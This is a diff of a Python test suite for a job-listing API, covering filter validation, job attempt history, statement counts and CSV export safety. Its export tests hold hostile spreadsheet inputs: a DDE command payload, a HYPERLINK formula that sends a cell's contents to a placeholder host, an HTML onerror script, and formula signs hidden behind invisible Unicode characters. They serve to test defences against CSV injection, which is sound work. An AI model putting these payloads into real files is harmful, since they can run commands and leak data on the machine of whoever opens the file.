@@ -176,11 +176,16 @@ def test_pages_of_a_filtered_list_repeat_and_skip_nothing(client, people):
     ("since=yesterday", "since"), ("since=2026-12-11", "since"), ("since=2026-12-11T00:00:00", "since"),
     ("until=2026-13-01T00:00:00Z", "until"), ("since=2026-12-11T00:00:00%2B23:59", None),
     ("since=0001-01-01T00:00:00%2B14:00", "since"), ("until=9999-12-31T23:59:59-14:00", "until"),
-    ("since=1e999", "since"), ("since=NaN", "since"),
+    ("since=1e999", "since"), ("since=NaN", "since"), ("since=2026", "since"), ("since=20261211", "since"),
+    ("since=0", "since"), ("since=-1", "since"), ("since=1786406400.5", "since"), ("until=20261211", "until"),
+    ("since=2026-12-11T05:30:00%2B05:30", None), ("since=2026-12-11%2000:00:00Z", None),
+    ("state=failed&state=cancelled", "state"), ("owner=me&owner=all", "owner"), ("before=9&language=c&before=9", "before"),
+    ("query=1", "query"), ("body=1", "body"), ("path=1", "path"),
 ])
 def test_an_unknown_or_malformed_parameter_is_a_400_that_names_it(client, people, query: str, field: str | None):
     """D-324: a mistyped filter must never give a wider list. The zone +23:59 is a time (None: it is served), which
-    PostgreSQL itself refuses as a zone: catches a time sent to it as it came."""
+    PostgreSQL itself refuses as a zone: catches a time sent to it as it came. Catches a date in digits alone taken as
+    seconds since 1970, which every job matches, and the last of two filters taken in silence (review 1)."""
     store(people[0])
     reply = client.get("/api/jobs?" + query, headers=bearer(session_for(people[0])))
     if field is None:
@@ -307,10 +312,33 @@ def test_a_job_lost_once_then_completed_shows_its_last_ending(client, people):
     assert ids(client, token) == [job]
 
 
+def test_a_job_lost_once_then_cancelled_while_it_waits_shows_no_attempt(client, people):
+    """Review 1: it never ran again, so the lost attempt's start, end reason and peak are not this ending's. A job
+    cancelled while it runs keeps its own."""
+    job, ran = store(people[0], "failed").job_id, store(people[0], "running").job_id
+    attempt(job, 1, DAY, "worker_lost", None, 12)
+    attempt(ran, 1, DAY, "cancelled")
+    with tx("E1") as t:
+        transition(t, ran, "cancelled", "E1", "cancelled by its owner")
+    steps: list[tuple[JobState, Engine]] = [("released", "E3"), ("queued", "E2"), ("cancelled", "E2")]
+    for step, actor in steps:
+        with tx(actor) as t:
+            transition(t, job, step, actor, step)
+    token = session_for(people[0])
+    names = ("outcome", "started_at", "end_reason", "verdict", "peak_ram_mib", "ended_at")
+    assert [the_job(client, token, job, state="cancelled")[name] for name in names] == [
+        "cancelled", None, None, None, None, last_ending(job)]
+    found = the_job(client, token, ran)
+    assert (datetime.fromisoformat(found["started_at"]), found["end_reason"]) == (DAY, "cancelled")
+
+
 def test_a_jobs_detail_says_what_its_row_in_the_list_says(client, people):
     """Every state and ending: the two reads agree. Catches an outcome of the detail read from the first ending, or shown
     for a job that waits again after a lost worker."""
     made, _ = world(people)
+    for n, job in enumerate(made):
+        if job.outcome in ("completed", "failed"):  # the cancelled ones here never left the queue
+            attempt(job.job_id, 1, DAY + timedelta(minutes=n), "completed" if job.outcome == "completed" else "crash", None, n)
     lost = store(people[0], "failed").job_id
     attempt(lost, 1, DAY, "worker_lost")
     steps: list[tuple[JobState, Engine]] = [("released", "E3"), ("queued", "E2")]
@@ -330,6 +358,11 @@ def test_a_jobs_detail_says_what_its_row_in_the_list_says(client, people):
     for job_id, job in listed.items():
         detail = client.get(f"/api/jobs/{job_id}", headers=bearer(token)).json()
         assert {name: detail[name] for name in shared} == {name: job[name] for name in shared}
+        last = detail["attempts"][-1] if detail["attempts"] and job["state"] != "queued" else {}
+        assert [last.get(name) for name in ("started_at", "end_reason", "peak_ram_mib")] == [
+            job[name] for name in ("started_at", "end_reason", "peak_ram_mib")]
+        endings = [row["at"] for row in detail["history"] if row["to"] in ("completed", "failed", "cancelled")]
+        assert job["ended_at"] == (endings[-1] if job["outcome"] else None)
     assert (listed[lost]["outcome"], listed[again]["outcome"]) == (None, "completed")
 
 
@@ -341,10 +374,8 @@ def test_a_jobs_detail_has_each_attempts_peak(client, people):
     assert [(a["attempt_no"], a["peak_ram_mib"]) for a in detail["attempts"]] == [(1, None), (2, 12)]
 
 
-def test_the_list_is_one_statement(client, people, monkeypatch):
-    """Catches a read per row: the whole page comes from one SELECT."""
-    for _ in range(5):
-        store(people[0], "completed")
+def counted_statements(monkeypatch) -> list[str]:
+    """Every statement run from now on."""
     ran: list[str] = []
     real = joblog.Tx.execute
 
@@ -352,8 +383,16 @@ def test_the_list_is_one_statement(client, people, monkeypatch):
         ran.append(str(query))
         return real(self, query, params)
 
-    token = session_for(people[0])
     monkeypatch.setattr(joblog.Tx, "execute", counted)
+    return ran
+
+
+def test_the_list_is_one_statement(client, people, monkeypatch):
+    """Catches a read per row: the whole page comes from one SELECT."""
+    for _ in range(5):
+        store(people[0], "completed")
+    token = session_for(people[0])
+    ran = counted_statements(monkeypatch)
     assert len(ids(client, token)) == 5
     assert len([query for query in ran if "FROM jobs" in query]) == 1 and not [q for q in ran if "FROM attempts a" in q
                                                                                and "FROM jobs" not in q]
@@ -447,12 +486,14 @@ def test_a_rare_ending_can_be_read_through_history_ended_idx(db, state: str):
 # ---- the export (question 4, D-323, D-326) ----------------------------------------------------------------------------
 
 INDIA = timezone(timedelta(hours=5, minutes=30))
-SIGNS = "=+-@\uff1d\uff0b\uff0d\uff20"  # and their full-width forms
+SIGNS = "=+-@\uff1d\uff0b\uff0d\uff20\ufe66\ufe62\ufe63\ufe6b"  # and their full-width and small forms
+HIDDEN = " \t\r\n\xa0\u200b\u2028\ufeff\u00ad\u034f\u061c\u115f\u180e\u3164\ufe0f"  # nothing, or a space, on the screen
 HOSTILE = [
     "=1+1", "+1+1", "-1+1", "@SUM(A1:A9)", "=cmd|' /C calc'!A0", "  =1+1", "\t=1+1", "\r=1+1", "\n=1+1",
     "Sum;=1+1", "Sum; +1", "Sum;;-1;@x", '"=1+1"', 'Sum;"=1+1"', 'Sum;""=1+1', "\uff1d1+1", "Sum;\uff20x",
     '=HYPERLINK("http://x/?"&A1,"y")', "a,=1+1", "a\r\n=1+1", "\x00=1", "\u2028=1", "\u200b=1", "Sum;\ufeff=1", "\xa0=1",
-    "\x85=1+1", "';=1", "<img src=x onerror=alert(1)>;=1",
+    "\x85=1+1", "';=1", "<img src=x onerror=alert(1)>;=1", "\u00ad=1+1", "\u034f=1", "\u061c-1", "\u115f=1", "\u180e=1",
+    "\u3164=1", "Sum;\ufe0f@x", "\ufe661+1", "Sum;\ufe621", "\ufe631", "\ufe6bx",
 ]
 
 
@@ -461,7 +502,7 @@ def rows_of(data: bytes, separator: str = ",") -> list[list[str]]:
 
 
 def is_formula(value: str) -> bool:
-    return value.strip(" \t\r\n\xa0\u200b\u2028\ufeff")[:1] in tuple(SIGNS)
+    return value.strip(HIDDEN)[:1] in tuple(SIGNS)
 
 
 @pytest.mark.parametrize("separator", [",", ";", "\t"])
@@ -560,7 +601,8 @@ def test_the_export_is_a_file_no_browser_reads_as_a_page(client, people):
     assert reply.headers["x-content-type-options"] == "nosniff" and reply.headers["cache-control"] == "no-store"
 
 
-@pytest.mark.parametrize("query", ["owner=all", "before=5", "language=rust", "usr_id=01FE24BCS901", "state=released"])
+@pytest.mark.parametrize("query", ["owner=all", "before=5", "language=rust", "usr_id=01FE24BCS901", "state=released",
+                                   "since=20261211", "state=failed&state=cancelled"])
 def test_a_filter_the_export_does_not_know_is_refused(client, people, query: str):
     reply = client.get("/api/jobs.csv?" + query, headers=bearer(session_for(people[2])))
     assert reply.status_code == 400 and reply.json()["field"] == query.split("=")[0]
@@ -577,12 +619,14 @@ def test_a_students_export_would_hold_their_own_jobs_only(people):
 
 def test_ten_thousand_jobs_pass_and_one_more_is_refused(client, db, people, monkeypatch):
     """D-323: refused, never cut. One statement reads the jobs at the cap, however many there are."""
+    ran = counted_statements(monkeypatch)
     monkeypatch.setattr(sys.modules[__name__], "JOBS", joblog.EXPORT_MAX)
     student = many(db, {})
     token = session_for(people[2])
     assert joblog.EXPORT_MAX == 10_000
     reply = client.get("/api/jobs.csv", headers=bearer(token))
     assert (reply.status_code, len(rows_of(reply.content))) == (200, 10_001)
+    assert len([query for query in ran if "FROM jobs" in query or "FROM attempts" in query]) == 1
     extra = store(people[0])
     refused = client.get("/api/jobs.csv", headers=bearer(token))
     assert (refused.status_code, refused.json()) == (400, {"error": joblog.TOO_MANY})
